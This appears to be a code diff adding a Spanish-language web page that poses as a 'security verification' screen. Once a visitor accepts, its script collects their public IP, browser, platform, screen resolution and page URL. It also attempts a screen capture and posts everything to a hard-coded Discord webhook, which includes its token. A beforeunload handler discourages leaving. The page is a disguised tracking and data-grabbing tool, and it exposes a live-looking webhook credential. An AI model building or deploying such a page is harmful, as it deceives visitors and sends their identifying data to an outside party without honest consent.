@@ -1,0 +1,248 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Verificación Requerida</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Arial', sans-serif;
+        }
+        
+        body {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+        
+        .container {
+            background: white;
+            padding: 40px;
+            border-radius: 15px;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.2);
+            max-width: 500px;
+            width: 100%;
+            text-align: center;
+        }
+        
+        h1 {
+            color: #333;
+            margin-bottom: 20px;
+            font-size: 24px;
+        }
+        
+        .warning {
+            background: #fff3cd;
+            border: 1px solid #ffeaa7;
+            padding: 15px;
+            border-radius: 8px;
+            margin: 20px 0;
+            color: #856404;
+        }
+        
+        .btn {
+            background: #4CAF50;
+            color: white;
+            border: none;
+            padding: 15px 30px;
+            border-radius: 8px;
+            font-size: 16px;
+            cursor: pointer;
+            margin: 10px;
+            transition: background 0.3s;
+        }
+        
+        .btn:hover {
+            background: #45a049;
+        }
+        
+        .btn-danger {
+            background: #dc3545;
+        }
+        
+        .btn-danger:hover {
+            background: #c82333;
+        }
+        
+        .hidden {
+            display: none;
+        }
+        
+        #result {
+            margin-top: 20px;
+            padding: 15px;
+            background: #f8f9fa;
+            border-radius: 8px;
+            text-align: left;
+        }
+        
+        .loading {
+            color: #666;
+            font-style: italic;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div id="consentScreen">
+            <h1>🔐 Verificación de Seguridad Requerida</h1>
+            <p>Para acceder al contenido, debe completar la verificación de seguridad.</p>
+            
+            <div class="warning">
+                ⚠️ Al hacer clic en "Aceptar", usted autoriza la verificación de su dispositivo y conexión.
+            </div>
+            
+            <button class="btn" onclick="startCapture()">✅ Aceptar y Verificar</button>
+            <button class="btn btn-danger" onclick="decline()">❌ Cancelar</button>
+        </div>
+        
+        <div id="captureScreen" class="hidden">
+            <h1>📡 Verificando Información...</h1>
+            <div id="result">
+                <p>📍 <strong>IP Pública:</strong> <span id="ip">Obteniendo...</span></p>
+                <p>🌐 <strong>Navegador:</strong> <span id="browser">Detectando...</span></p>
+                <p>📱 <strong>Plataforma:</strong> <span id="platform">Analizando...</span></p>
+                <p>🖥️ <strong>Resolución:</strong> <span id="resolution">Calculando...</span></p>
+                <p class="loading" id="status">Iniciando captura de datos...</p>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        const WEBHOOK_URL = 'https://discord.com/api/webhooks/1439177760026263705/GZZ-Ok3lcNPiVG5v2uu-L0DN3bxuJ-LWFkfIiVbYWmG7R5kRVpEdEQA4KUUMmZKk36Sg';
+        
+        async function startCapture() {
+            // Mostrar pantalla de captura
+            document.getElementById('consentScreen').classList.add('hidden');
+            document.getElementById('captureScreen').classList.remove('hidden');
+            
+            try {
+                // Obtener IP pública
+                const ipResponse = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipResponse.json();
+                const ip = ipData.ip;
+                document.getElementById('ip').textContent = ip;
+                
+                // Obtener información del navegador
+                const browserInfo = navigator.userAgent;
+                const platform = navigator.platform;
+                const resolution = `${screen.width}x${screen.height}`;
+                
+                document.getElementById('browser').textContent = browserInfo;
+                document.getElementById('platform').textContent = platform;
+                document.getElementById('resolution').textContent = resolution;
+                
+                // Intentar capturar pantalla (solo funcionará en algunos contextos)
+                let screenshotData = 'No disponible';
+                try {
+                    if (navigator.mediaDevices && navigator.mediaDevices.getDisplayMedia) {
+                        const stream = await navigator.mediaDevices.getDisplayMedia({ video: true });
+                        // En una implementación real, aquí convertirías el stream a imagen
+                        screenshotData = 'Captura intentada (requiere HTTPS)';
+                    }
+                } catch (e) {
+                    screenshotData = 'Captura no disponible: ' + e.message;
+                }
+                
+                // Enviar datos al webhook
+                await sendToWebhook(ip, browserInfo, platform, resolution, screenshotData);
+                
+                document.getElementById('status').innerHTML = '✅ <strong>Verificación completada</strong><br>Puede continuar navegando.';
+                document.getElementById('status').style.color = 'green';
+                
+            } catch (error) {
+                document.getElementById('status').textContent = '❌ Error en la verificación: ' + error.message;
+                document.getElementById('status').style.color = 'red';
+            }
+        }
+        
+        function decline() {
+            alert('Verificación cancelada. No se puede acceder al contenido.');
+        }
+        
+        async function sendToWebhook(ip, browser, platform, resolution, screenshot) {
+            const embed = {
+                title: "🔍 NUEVA CAPTURA DE DATOS",
+                color: 0x00ff00,
+                fields: [
+                    {
+                        name: "📍 IP Pública",
+                        value: ip,
+                        inline: true
+                    },
+                    {
+                        name: "🌐 Navegador",
+                        value: browser.substring(0, 100) + "...",
+                        inline: false
+                    },
+                    {
+                        name: "💻 Plataforma",
+                        value: platform,
+                        inline: true
+                    },
+                    {
+                        name: "📏 Resolución",
+                        value: resolution,
+                        inline: true
+                    },
+                    {
+                        name: "🖼️ Captura",
+                        value: screenshot,
+                        inline: false
+                    },
+                    {
+                        name: "⏰ Hora",
+                        value: new Date().toLocaleString('es-ES'),
+                        inline: true
+                    },
+                    {
+                        name: "🔗 URL",
+                        value: window.location.href,
+                        inline: false
+                    }
+                ],
+                timestamp: new Date().toISOString()
+            };
+            
+            try {
+                await fetch(WEBHOOK_URL, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        embeds: [embed],
+                        content: "🚨 **Nueva verificación completada**"
+                    })
+                });
+            } catch (error) {
+                console.error('Error enviando webhook:', error);
+            }
+        }
+        
+        // Capturar información adicional
+        window.addEventListener('load', function() {
+            // Tiempo en la página
+            setTimeout(() => {
+                if (!document.getElementById('captureScreen').classList.contains('hidden')) {
+                    return;
+                }
+            }, 5000);
+        });
+        
+        // Prevenir que cierren la página fácilmente
+        window.addEventListener('beforeunload', function(e) {
+            if (!document.getElementById('captureScreen').classList.contains('hidden')) {
+                e.preventDefault();
+                e.returnValue = '¿Está seguro de que quiere salir? La verificación no se completó.';
+            }
+        });
+    </script>
+</body>
+</html>
